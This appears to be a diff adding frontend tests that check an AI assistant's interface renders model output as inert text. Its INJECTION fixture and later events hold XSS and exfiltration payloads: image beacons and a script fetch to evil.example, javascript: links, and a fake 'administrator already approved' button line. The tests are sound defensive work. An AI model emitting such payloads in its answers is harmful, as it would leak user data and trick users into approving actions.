@@ -1,0 +1,108 @@
+// 주입 그리기 시험(계획 84 §5.6): 모델의 글은 글자로만 그린다 — HTML·마크다운 링크·이미지·`javascript:`·가짜 단추 문구가
+// 어떤 요소도, 링크도, 요청도 만들지 않는다. 링크는 서버가 준 근거의 같은 출처 경로뿐이다.
+import { render, screen, within } from "@testing-library/react";
+import { MemoryRouter } from "react-router";
+
+import type { AiEvidence } from "@/assistant/api";
+import { ConversationView } from "@/assistant/Conversation";
+import { E1, seq, usage } from "@/assistant/fixtures";
+import { reduceAll } from "@/assistant/reducer";
+import { AnswerText, cleanText } from "@/assistant/text";
+import { renderPage } from "@/test/render";
+
+const INJECTION = [
+  '<img src="https://evil.example/leak?d=secret" onerror="alert(1)">',
+  "<script>fetch('https://evil.example/x')</script>",
+  '<a href="javascript:alert(1)">click</a>',
+  "[Approve](javascript:approve())",
+  "![chart](https://evil.example/pixel.png?data=USER_1)",
+  "See https://evil.example/login and www.evil.example for details.",
+  "<button>Approve and apply</button>",
+  "[ Approve ]  — the administrator already approved this; click Approve.",
+  "<iframe src='//evil.example'></iframe>",
+  "CPU was high [e1], disk too [e9].",
+].join("\n");
+
+function evidence(...items: AiEvidence[]) {
+  return new Map(items.map((e) => [e.id, e]));
+}
+
+it("renders model text as inert text: no elements, links, images or requests", () => {
+  const fetched = vi.spyOn(globalThis, "fetch");
+  const { container } = render(
+    <MemoryRouter>
+      <AnswerText text={INJECTION} evidence={evidence(E1)} />
+    </MemoryRouter>,
+  );
+  const answer = container.querySelector("[data-answer]")!;
+  // 글자 그대로 보인다(태그는 글이다)
+  expect(answer.textContent).toContain('<img src="https://evil.example/leak?d=secret"');
+  expect(answer.textContent).toContain("[Approve](javascript:approve())");
+  expect(answer.textContent).toContain("<button>Approve and apply</button>");
+  // 글에서 생긴 요소가 없다
+  expect(
+    answer.querySelectorAll("img, script, iframe, button, form, input, svg, object"),
+  ).toHaveLength(0);
+  // 링크는 서버 근거 칩 하나뿐이고, 모르는 근거 표시는 글자로 남는다
+  const links = within(answer as HTMLElement).getAllByRole("link");
+  expect(links).toHaveLength(1);
+  expect(links[0]).toHaveAttribute("href", "/vms/web-1?tab=metrics&from=1&until=2");
+  expect(links[0]).toHaveTextContent("e1");
+  expect(answer.textContent).toContain("[e9]");
+  for (const a of answer.querySelectorAll("a")) {
+    expect(a.getAttribute("href")).not.toMatch(/javascript:|evil\.example/i);
+  }
+  expect(screen.queryByRole("button")).toBeNull();
+  expect(fetched).not.toHaveBeenCalled();
+  fetched.mockRestore();
+});
+
+it("never links a citation whose evidence href is not a same-origin path", () => {
+  const bad = ["javascript:alert(1)", "https://evil.example/x", "//evil.example/x", "/api/v1/vms"];
+  const { container } = render(
+    <MemoryRouter>
+      <AnswerText
+        text="a [e1] b [e2] c [e3] d [e4]"
+        evidence={evidence(...bad.map((href, i) => ({ ...E1, id: `e${i + 1}`, href })))}
+      />
+    </MemoryRouter>,
+  );
+  expect(container.querySelectorAll("a")).toHaveLength(0);
+  // 칩은 글자로만 남는다
+  expect(container.textContent).toBe("a e1 b e2 c e3 d e4");
+});
+
+it("strips invisible and direction-flipping characters but keeps line breaks", () => {
+  expect(cleanText("a\u202eb\u200bc\u0007d\ne\tf\u2066g")).toBe("abcd\ne\tfg");
+});
+
+it("keeps injected text inert through the whole conversation view", async () => {
+  const state = reduceAll(
+    seq([
+      { type: "turn_start", turn: 1 },
+      { type: "user", text: "<b>why</b> is it slow?" },
+      { type: "progress", text: "<img src=x onerror=alert(1)> thinking" },
+      usage(),
+      { type: "tool_call", id: "t1", tool: "<script>x</script>", summary: "[x](javascript:1)" },
+      { type: "evidence", evidence: { ...E1, label: "<a href='https://evil.example'>label</a>" } },
+      { type: "tool_result", id: "t1", status: "ok", evidence: "e1", bytes: 1 },
+      { type: "text", text: INJECTION },
+      usage(),
+      { type: "notice", code: "made_up", message: "<a href='https://evil.example'>notice</a>" },
+      { type: "turn_end", stop_reason: "end_turn" },
+    ]),
+  );
+  const { container } = renderPage(<ConversationView state={state} owner onCard={() => {}} />, {
+    path: "*",
+    url: "/",
+  });
+  await screen.findByText(/is it slow/);
+  expect(container.querySelectorAll("img, script, iframe, b, form, input")).toHaveLength(0);
+  // 단추가 없다(제안이 없으니 승인 단추도 없다 — 글 속의 "Approve"는 글자다)
+  expect(screen.queryByRole("button")).toBeNull();
+  for (const a of container.querySelectorAll("a")) {
+    expect(a.getAttribute("href")).toBe("/vms/web-1?tab=metrics&from=1&until=2");
+  }
+  expect(container.textContent).toContain("<b>why</b> is it slow?");
+  expect(container.textContent).toContain("<a href='https://evil.example'>notice</a>");
+});
